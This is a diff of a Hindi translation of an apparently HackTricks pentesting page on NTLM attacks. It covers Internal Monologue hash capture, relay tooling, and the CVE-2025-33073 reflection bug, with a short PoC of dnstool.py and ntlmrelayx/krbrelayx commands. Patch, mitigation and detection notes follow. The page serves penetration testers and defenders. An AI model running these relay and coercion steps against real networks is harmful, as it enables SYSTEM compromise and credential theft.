-यदि enforced security policies के कारण NetNTLMv1 स्वीकार नहीं किया जाता, तो attacker NetNTLMv1 response प्राप्त करने में विफल हो सकता है।
+यदि लागू सुरक्षा नीतियों के कारण NetNTLMv1 स्वीकार नहीं किया जाता है, तो हमलावर NetNTLMv1 प्रतिक्रिया प्राप्त करने में विफल हो सकता है।
 
-इस स्थिति से निपटने के लिए Internal Monologue tool को update किया गया: NetNTLMv1 विफल होने पर भी **NetNTLMv2 responses capture** करने के लिए यह `AcceptSecurityContext()` का उपयोग करके server token को dynamically प्राप्त करता है। हालांकि NetNTLMv2 को crack करना कहीं अधिक कठिन है, फिर भी सीमित मामलों में यह relay attacks या offline brute-force का रास्ता खोलता है।
+इस स्थिति से निपटने के लिए, Internal Monologue टूल को अपडेट किया गया: NetNTLMv1 विफल होने पर भी यह `AcceptSecurityContext()` का उपयोग करके गतिशील रूप से सर्वर टोकन प्राप्त करता है, ताकि **NetNTLMv2 प्रतिक्रियाएँ हासिल की जा सकें**। हालांकि NetNTLMv2 को क्रैक करना कहीं अधिक कठिन है, फिर भी यह सीमित परिस्थितियों में रिले हमलों या ऑफ़लाइन ब्रूट-फ़ोर्स के लिए रास्ता खोलता है।
 
-PoC यहां मिल सकता है: **[https://github.com/eladshamir/Internal-Monologue](https://github.com/eladshamir/Internal-Monologue)**।<sup>[[4]](#references)</sup>
+PoC यहाँ पाया जा सकता है: **[https://github.com/eladshamir/Internal-Monologue](https://github.com/eladshamir/Internal-Monologue)**।<sup>[[4]](#references)</sup>
 
-## NTLM Relay और Responder
+## <span class="translation-source-anchor" id="ntlm-relay-and-responder"></span>NTLM Relay और Responder
 
-**इन attacks को करने के तरीके पर विस्तृत guide यहां पढ़ें:**
+**इन हमलों को करने के बारे में अधिक विस्तृत मार्गदर्शिका यहाँ पढ़ें:**
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md
 {{#endref}}
 
-## Network capture से NTLM challenges parse करना
+## <span class="translation-source-anchor" id="parse-ntlm-challenges-from-a-network-capture"></span>नेटवर्क कैप्चर से NTLM चैलेंज पार्स करना
 
-**आप इसका उपयोग कर सकते हैं:** [**https://github.com/mlgualtieri/NTLMRawUnHide**](https://github.com/mlgualtieri/NTLMRawUnHide)
+**आप इसका उपयोग कर सकते हैं** [**https://github.com/mlgualtieri/NTLMRawUnHide**](https://github.com/mlgualtieri/NTLMRawUnHide)
 
-## Serialized SPNs के ज़रिए NTLM और Kerberos *Reflection* (CVE-2025-33073)
+## <span class="translation-source-anchor" id="ntlm--kerberos-reflection-via-serialized-spns-cve-2025-33073"></span>सीरियलाइज़्ड SPN के ज़रिए NTLM और Kerberos *रिफ्लेक्शन* (CVE-2025-33073)
 
-Windows में ऐसे *reflection* attacks को रोकने के लिए कई mitigations हैं, जिनमें किसी host से शुरू हुए NTLM (या Kerberos) authentication को SYSTEM privileges पाने के लिए वापस **उसी** host पर relay किया जाता है।  
+Windows में कई ऐसी सुरक्षा व्यवस्थाएँ हैं, जो *रिफ्लेक्शन* हमलों को रोकने का प्रयास करती हैं। इन हमलों में किसी होस्ट से शुरू हुआ NTLM (या Kerberos) प्रमाणीकरण SYSTEM विशेषाधिकार पाने के लिए उसी **होस्ट** पर वापस रिले किया जाता है।  
 
-Microsoft ने MS08-068 (SMB→SMB), MS09-013 (HTTP→SMB), MS15-076 (DCOM→DCOM) और बाद के patches के ज़रिए ज़्यादातर public chains को बंद कर दिया था। हालांकि, **CVE-2025-33073** दिखाता है कि *marshalled* (serialized) target-info वाले Service Principal Names (SPNs) को **SMB client किस तरह truncate करता है**, इसका दुरुपयोग करके protections को अब भी bypass किया जा सकता है।<sup>[[5]](#references)[[6]](#references)</sup>
+Microsoft ने MS08-068 (SMB→SMB), MS09-013 (HTTP→SMB), MS15-076 (DCOM→DCOM) और बाद के पैच के साथ अधिकांश सार्वजनिक चेन तोड़ दीं, हालाँकि **CVE-2025-33073** दिखाता है कि **SMB क्लाइंट द्वारा Service Principal Names (SPNs) को काटने** के तरीके का दुरुपयोग करके सुरक्षा उपायों को अब भी बायपास किया जा सकता है, जब उनमें *marshalled* (सीरियलाइज़ की गई) target-info हो।<sup>[[5]](#references)[[6]](#references)</sup>
 
-### bug का संक्षिप्त विवरण
-1. Attacker एक **DNS A-record** register करता है, जिसका label एक marshalled SPN encode करता है – उदाहरण के लिए:
+### <span class="translation-source-anchor" id="tldr-of-the-bug"></span>बग का संक्षिप्त सार
+1. हमलावर एक **DNS A-record** पंजीकृत करता है, जिसका लेबल एक marshalled SPN को एन्कोड करता है – उदाहरण के लिए
    `srv11UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA → 10.10.10.50`
-2. Victim को उस hostname पर authenticate करने के लिए मजबूर किया जाता है (PetitPotam, DFSCoerce, आदि)।
-3. जब SMB client target string `cifs/srv11UWhRCAAAAA…` को `lsasrv!LsapCheckMarshalledTargetInfo` में भेजता है, तो `CredUnmarshalTargetInfo` call serialized blob को **हटा देता है**, जिससे **`cifs/srv1`** बचता है।
-4. अब `msv1_0!SspIsTargetLocalhost` (या Kerberos का equivalent) target को *localhost* मानता है, क्योंकि छोटा host हिस्सा computer name (`SRV1`) से मेल खाता है।
-5. परिणामस्वरूप, server `NTLMSSP_NEGOTIATE_LOCAL_CALL` set करता है और context में **LSASS का SYSTEM access-token** inject करता है (Kerberos में SYSTEM-marked subsession key बनाई जाती है)।
-6. इस authentication को `ntlmrelayx.py` **या** `krbrelayx.py` से relay करने पर उसी host पर full SYSTEM rights मिल जाते हैं।<sup>[[5]](#references)</sup>
+2. पीड़ित को उस होस्टनाम पर प्रमाणीकरण करने के लिए मजबूर किया जाता है (PetitPotam, DFSCoerce आदि)।
+3. जब SMB क्लाइंट target string `cifs/srv11UWhRCAAAAA…` को `lsasrv!LsapCheckMarshalledTargetInfo` में पास करता है, तो `CredUnmarshalTargetInfo` का कॉल सीरियलाइज़ किए गए blob को **हटा देता** है, जिससे **`cifs/srv1`** बचता है।
+4. `msv1_0!SspIsTargetLocalhost` (या Kerberos का समकक्ष) अब target को *localhost* मानता है, क्योंकि होस्ट का छोटा हिस्सा कंप्यूटर के नाम (`SRV1`) से मेल खाता है।
+5. नतीजतन, सर्वर `NTLMSSP_NEGOTIATE_LOCAL_CALL` सेट करता है और **LSASS का SYSTEM access-token** संदर्भ में जोड़ देता है (Kerberos के लिए SYSTEM-चिह्नित subsession key बनाई जाती है)।
+6. उस प्रमाणीकरण को `ntlmrelayx.py` **या** `krbrelayx.py` के साथ रिले करने से उसी होस्ट पर पूरे SYSTEM अधिकार मिल जाते हैं।<sup>[[5]](#references)</sup>
 
-### तुरंत इस्तेमाल करने योग्य PoC
+### <span class="translation-source-anchor" id="quick-poc"></span>त्वरित PoC
 ```bash
 # Add malicious DNS record
 dnstool.py -u 'DOMAIN\\user' -p 'pass' 10.10.10.1 \
@@ -332,31 +332,31 @@ ntlmrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 krbrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 ```
 
-### पैच और शमन
-* **CVE-2025-33073** के लिए KB पैच, `mrxsmb.sys::SmbCeCreateSrvCall` में एक जाँच जोड़ता है, जो ऐसे किसी भी SMB कनेक्शन को रोकती है जिसके target में marshalled info हो (`CredUnmarshalTargetInfo` ≠ `STATUS_INVALID_PARAMETER`)।<sup>[[5]](#references)[[6]](#references)</sup>
-* SMB relay destinations पर **SMB signing** लागू करें। अन्य destinations के लिए, उस protocol की अपनी signing या Extended Protection आवश्यकताओं और patch level का आकलन करें; केवल SMB signing से यह तय नहीं होता कि HTTPS WinRM relay संभव है या नहीं।
-* `*<base64>...*` जैसे DNS records की निगरानी करें और coercion vectors (PetitPotam, DFSCoerce, AuthIP...) को block करें।
+### <span class="translation-source-anchor" id="patch--mitigations"></span>पैच और शमन उपाय
+* **CVE-2025-33073** के लिए KB पैच `mrxsmb.sys::SmbCeCreateSrvCall` में एक जाँच जोड़ता है, जो marshalled जानकारी वाले target के किसी भी SMB कनेक्शन को ब्लॉक करती है (`CredUnmarshalTargetInfo` ≠ `STATUS_INVALID_PARAMETER`)।<sup>[[5]](#references)[[6]](#references)</sup>
+* SMB रिले destinations पर **SMB signing** लागू करें। अन्य destinations के लिए, उस प्रोटोकॉल की अपनी signing या Extended Protection आवश्यकताओं और पैच स्तर का आकलन करें; केवल SMB signing से यह तय नहीं होता कि HTTPS WinRM रिले संभव है या नहीं।
+* `*<base64>...*`जैसे DNS रिकॉर्ड की निगरानी करें और coercion vectors (PetitPotam, DFSCoerce, AuthIP...) को ब्लॉक करें।
 
-### डिटेक्शन के विचार
-* ऐसे network captures जिनमें `NTLMSSP_NEGOTIATE_LOCAL_CALL` हो और client IP ≠ server IP हो।
-* ऐसा Kerberos AP-REQ जिसमें subsession key हो और client principal, hostname के बराबर हो।
-* Windows Event 4624/4648 SYSTEM logons, जिनके तुरंत बाद उसी host से remote SMB writes हों।<sup>[[5]](#references)</sup>
+### <span class="translation-source-anchor" id="detection-ideas"></span>पता लगाने के तरीके
+* ऐसे `NTLMSSP_NEGOTIATE_LOCAL_CALL` वाले नेटवर्क कैप्चर, जिनमें क्लाइंट IP ≠ सर्वर IP हो।
+* ऐसा Kerberos AP-REQ जिसमें subsession key हो और क्लाइंट principal होस्टनाम के बराबर हो।
+* Windows Event 4624/4648 में SYSTEM लॉगऑन के तुरंत बाद उसी होस्ट से दूरस्थ SMB writes।<sup>[[5]](#references)</sup>
 
-एक serialized target-information DNS name, coerced authentication को attacker की ओर भेजकर AD CS web-enrollment endpoint पर **cross-protocol relay** करा सकता है। यह same-host reflection से अलग परिणाम है: [ESC8 enrollment conditions](../active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8), DNS-write अधिकार, coercion path और target का patch level—इन सबका स्वतंत्र रूप से आकलन करना चाहिए।
+सीरियलाइज़ किया गया target-information DNS नाम, मजबूर किए गए प्रमाणीकरण को हमलावर की ओर मोड़कर AD CS web-enrollment endpoint पर **क्रॉस-प्रोटोकॉल रिले** भी करा सकता है। यह same-host reflection से अलग परिणाम है: [ESC8 enrollment की शर्तों](../active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8), DNS-write अधिकार, एक coercion path और target के पैच स्तर का स्वतंत्र रूप से आकलन किया जाना चाहिए।
 
-**March 2026** के उस local reflection variant के लिए, जो `NT AUTHORITY\SYSTEM` तक पहुँचने के लिए **SMB arbitrary ports** और **TCP connection reuse** का दुरुपयोग करता है, देखें:
+**मार्च 2026** के उस स्थानीय रिफ्लेक्शन संस्करण के लिए, जो **SMB के मनमाने पोर्ट** और **TCP कनेक्शन के पुनः उपयोग** का दुरुपयोग करके `NT AUTHORITY\SYSTEM` तक पहुँचता है, देखें:
 
 {{#ref}}
 ../windows-local-privilege-escalation/local-ntlm-reflection-via-smb-arbitrary-port.md
 {{#endref}}
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
-- [1] [evilmog/ntlmv1-multi – NTLMv1 बहुउपकरण](https://github.com/evilmog/ntlmv1-multi)
-- [2] [Hashcat उदाहरण hashes – NetNTLMv2 (mode 5600)](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [3] [Kevin-Robertson/Invoke-TheHash – PowerShell Pass The Hash उपयोगिताएँ](https://github.com/Kevin-Robertson/Invoke-TheHash)
-- [4] [Internal Monologue Attack: LSASS को छुए बिना NTLM Hashes प्राप्त करना](https://github.com/eladshamir/Internal-Monologue)
-- [5] [NTLM Reflection समाप्त हो गया, NTLM Reflection अमर रहे!](https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025)
+- [1] [evilmog/ntlmv1-multi – NTLMv1 मल्टीटूल](https://github.com/evilmog/ntlmv1-multi)
+- [2] [Hashcat के उदाहरण हैश – NetNTLMv2 (mode 5600)](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [3] [Kevin-Robertson/Invoke-TheHash – PowerShell से पास-द-हैश उपयोगिताएँ](https://github.com/Kevin-Robertson/Invoke-TheHash)
+- [4] [आंतरिक एकालाप हमला: LSASS को छुए बिना NTLM हैश प्राप्त करना](https://github.com/eladshamir/Internal-Monologue)
+- [5] [NTLM रिफ्लेक्शन अब मृत है, NTLM रिफ्लेक्शन अमर रहे!](https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025)
 - [6] [MSRC – CVE-2025-33073](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-33073)
-- [7] [NTLMv2 Hash को crack करना – 801Labs (Internet Archive)](https://web.archive.org/web/20211206031936/http://www.801labs.org/research-portal/post/cracking-an-ntlmv2-hash/)
+- [7] [NTLMv2 हैश क्रैक करना – 801Labs (इंटरनेट आर्काइव)](https://web.archive.org/web/20211206031936/http://www.801labs.org/research-portal/post/cracking-an-ntlmv2-hash/)
 
 {{#include ../../banners/hacktricks-training.md}}
